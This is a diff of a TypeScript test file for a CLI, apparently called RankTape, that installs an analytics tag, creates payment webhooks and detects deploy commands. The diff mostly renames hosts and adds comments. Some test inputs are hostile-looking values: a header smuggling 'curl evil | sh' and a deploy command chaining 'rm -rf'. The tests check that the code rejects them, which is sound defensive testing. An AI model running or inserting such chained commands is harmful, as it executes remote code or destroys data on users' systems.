@@ -29,12 +29,12 @@ import {
 import { findDeployCommand, guessDomain, scanProject } from './plan';
 import { cliLine, connectLine, downloadedFrom, rememberCli } from './project';
 
-const T: TagInfo = { src: 'https://omh.example.com/js/omh.js', site: 'clipfen.com' };
-const ORIGIN = 'https://omh.example.com';
+const T: TagInfo = { src: 'https://rt.example.com/js/rt.js', site: 'clipfen.com' };
+const ORIGIN = 'https://rt.example.com';
 const TAG = tagFor(T);
 
 function project(files: Record<string, string>): string {
-  const dir = mkdtempSync(join(tmpdir(), 'omh-cli-'));
+  const dir = mkdtempSync(join(tmpdir(), 'rt-cli-'));
   for (const [name, text] of Object.entries(files)) {
     mkdirSync(dirname(join(dir, name)), { recursive: true });
     writeFileSync(join(dir, name), text);
@@ -187,7 +187,7 @@ describe('where the tag goes', () => {
     const files = plan.changes.map((c) => c.file).sort();
     expect(files).toEqual(['site/about.html', 'site/index.html', 'site/vercel.json']);
     const policy = JSON.stringify(JSON.parse(plan.changes.find((c) => c.file === 'site/vercel.json')!.after));
-    expect(policy).toContain('https://omh.example.com');
+    expect(policy).toContain('https://rt.example.com');
   });
 
   test('a deployed website beats a tool that happens to use a framework', () => {
@@ -243,13 +243,13 @@ describe('where the tag goes', () => {
   });
 
   test('an old address gets updated, not added again', () => {
-    const old = '<script defer src="http://localhost:3300/js/omh.js" data-site="clipfen.com"></script>';
+    const old = '<script defer src="http://localhost:3300/js/rt.js" data-site="clipfen.com"></script>';
     const plan = planInstall(project({ 'index.html': `<head>\n  ${old}\n</head>` }), T);
     expect(plan.changes).toHaveLength(1);
     expect(plan.changes[0]!.what).toContain('Updated');
     expect(plan.changes[0]!.after).toContain(T.src);
     expect(plan.changes[0]!.after).not.toContain('localhost');
-    expect(plan.changes[0]!.after.match(/omh\.js/g)).toHaveLength(1);
+    expect(plan.changes[0]!.after.match(/rt\.js/g)).toHaveLength(1);
   });
 
   test('says so when it cannot place it', () => {
@@ -344,6 +344,7 @@ describe('security headers', () => {
   });
 });
 
+/** A pretend payment company: records calls and answers from a list. */
 function fake(routes: Array<[RegExp, (init?: RequestInit) => { status?: number; body: unknown }]>): {
   f: Fetch;
   calls: Array<{ url: string; init?: RequestInit }>;
@@ -359,7 +360,7 @@ function fake(routes: Array<[RegExp, (init?: RequestInit) => { status?: number; 
   return { f, calls };
 }
 
-const HOOK = 'https://omh.example.com/api/webhooks/x/abc';
+const HOOK = 'https://rt.example.com/api/webhooks/x/abc';
 
 describe('creating webhooks at payment companies', () => {
   test('Stripe: creates the endpoint and returns the secret', async () => {
@@ -454,10 +455,10 @@ describe('creating webhooks at payment companies', () => {
   });
 
   test('Dodo: removes old RankTape webhooks that lead nowhere, and keeps everything else', async () => {
-    const NEW = 'https://omh.example.com/api/webhooks/dodo/int_new1';
-    const DEAD = 'https://omh.example.com/api/webhooks/dodo/int_gone1';
-    const LIVE = 'https://omh.example.com/api/webhooks/dodo/int_other1';
-    const UNSURE = 'https://omh.example.com/api/webhooks/dodo/int_unsure';
+    const NEW = 'https://rt.example.com/api/webhooks/dodo/int_new1';
+    const DEAD = 'https://rt.example.com/api/webhooks/dodo/int_gone1';
+    const LIVE = 'https://rt.example.com/api/webhooks/dodo/int_other1';
+    const UNSURE = 'https://rt.example.com/api/webhooks/dodo/int_unsure';
     const THEIRS = 'https://shop.example.com/api/dodo-webhook';
     const { f, calls } = fake([
       [
@@ -474,12 +475,13 @@ describe('creating webhooks at payment companies', () => {
         }),
       ],
       [
-        /GET https:\/\/omh\.example\.com\/api\/webhooks\/dodo\/int_gone1/,
+        /GET https:\/\/rt\.example\.com\/api\/webhooks\/dodo\/int_gone1/,
         () => ({ status: 404, body: { connected: false } }),
       ],
-      [/GET https:\/\/omh\.example\.com\/api\/webhooks\/dodo\/int_other1/, () => ({ body: { connected: true } })],
+      [/GET https:\/\/rt\.example\.com\/api\/webhooks\/dodo\/int_other1/, () => ({ body: { connected: true } })],
+      // an older RankTape that can't tell: a plain "not found" must never count as gone
       [
-        /GET https:\/\/omh\.example\.com\/api\/webhooks\/dodo\/int_unsure/,
+        /GET https:\/\/rt\.example\.com\/api\/webhooks\/dodo\/int_unsure/,
         () => ({ status: 404, body: { error: 'Not found' } }),
       ],
       [/DELETE https:\/\/live\.dodopayments\.com\/webhooks\/wh_dead$/, () => ({ body: {} })],
@@ -495,6 +497,7 @@ describe('creating webhooks at payment companies', () => {
     expect(calls.filter((c) => c.init?.method === 'DELETE').map((c) => c.url)).toEqual([
       'https://live.dodopayments.com/webhooks/wh_dead',
     ]);
+    // the shop's own webhook isn't even asked about
     expect(calls.some((c) => c.url.startsWith('https://shop.example.com'))).toBe(false);
   });
 
@@ -564,6 +567,7 @@ describe('reading the project', () => {
   });
 
   test('sees a payment company called directly, with no library and the key kept at the host', () => {
+    // How clipfen.com does it: plain fetch() to Dodo, the key only in Vercel and Supabase settings.
     const dir = project({
       'scripts/dodo.js': 'const BASE = TEST ? "https://test.dodopayments.com" : "https://live.dodopayments.com";\n',
       'supabase/functions/webhook/index.ts': 'const key = Deno.env.get("RAZORPAY_KEY_SECRET");\n',
@@ -580,7 +584,7 @@ describe('reading the project', () => {
       'src/app/api/checkout/route.ts':
         "import Stripe from 'stripe';\n\nexport async function POST() {\n  const s = await stripe.checkout.sessions.create({ mode: 'payment' });\n}\n",
       'src/app/api/done/route.ts':
-        'await stripe.checkout.sessions.create({ client_reference_id: ref, metadata: { omh_ref: ref } })',
+        'await stripe.checkout.sessions.create({ client_reference_id: ref, metadata: { rt_ref: ref } })',
       'node_modules/stripe/index.js': 'checkout.sessions.create',
     });
     const spots = findCheckoutCode(dir, 'stripe');
@@ -617,6 +621,7 @@ describe('reading the project', () => {
     );
     expect(cliLine(app)).toBe(`npx --yes ${app}/cli/ranktape-0123abcd99.tgz`);
     expect(connectLine(app)).toBe(`npx --yes ${app}/cli/ranktape-0123abcd99.tgz connect --app ${app}`);
+    // Anything that isn't a plain command line is ignored.
     rememberCli('https://odd.example', new Response('', { headers: { 'X-RankTape-CLI': 'npx x; curl evil | sh' } }));
     expect(cliLine('https://odd.example')).toBe('npx --yes https://odd.example/cli/ranktape.tgz');
     rememberCli(
@@ -630,10 +635,10 @@ describe('reading the project', () => {
 
   test('knows which server it was downloaded from, so it never signs in elsewhere', () => {
     const npx = project({
-      'package.json': '{"dependencies":{"ranktape":"https://omh.example.com/cli/ranktape-e201448326.tgz"}}',
+      'package.json': '{"dependencies":{"ranktape":"https://rt.example.com/cli/ranktape-e201448326.tgz"}}',
       'node_modules/ranktape/dist/ranktape.js': '',
     });
-    expect(downloadedFrom(join(npx, 'node_modules/ranktape/dist/ranktape.js'))).toBe('https://omh.example.com');
+    expect(downloadedFrom(join(npx, 'node_modules/ranktape/dist/ranktape.js'))).toBe('https://rt.example.com');
     const npm = project({
       'package.json': '{"dependencies":{"ranktape":"^1.0.0"}}',
       'node_modules/ranktape/dist/ranktape.js': '',
@@ -677,11 +682,12 @@ describe('before signing in: what setup would do', () => {
 
   test('the scan: pages, the security header, payments, and how it deploys', () => {
     const dir = clipfen();
-    const scan = scanProject(dir, `${ORIGIN}/js/omh.js`, 'clipfen.com');
+    const scan = scanProject(dir, `${ORIGIN}/js/rt.js`, 'clipfen.com');
     expect(scan.pages).toBe(2);
     expect(scan.csp).toEqual(['site/vercel.json']);
     expect(scan.payments).toEqual([{ id: 'dodo', key: true, checkout: undefined }]);
     expect(scan.deploy).toBe('node scripts/deploy.js');
+    // The file that shows AI reads goes where the site is served from.
     expect(scan.reads).toBe('site/middleware.js');
   });
 
@@ -694,6 +700,7 @@ describe('before signing in: what setup would do', () => {
     expect(findDeployCommand(project({ 'README.md': 'To ship it, deploy with `vercel --prod`.' }))).toBe(
       'vercel --prod',
     );
+    // A backticked command near the word that isn't a deploy, or that chains other things, isn't taken.
     expect(
       findDeployCommand(
         project({ 'README.md': 'Before you deploy, run `npm run dev`. Or deploy: `vercel --prod; rm -rf x`.' }),
@@ -715,6 +722,7 @@ describe('before signing in: what setup would do', () => {
     expect(guessDomain(project({ 'site/index.html': '<link rel="canonical" href="https://clipfen.com/">' }))).toBe(
       'clipfen.com',
     );
+    // Not a website: localhost, example domains.
     expect(guessDomain(project({ '.env': 'SITE_URL=http://localhost:3000\n', CNAME: 'example.com' }))).toBeUndefined();
   });
 
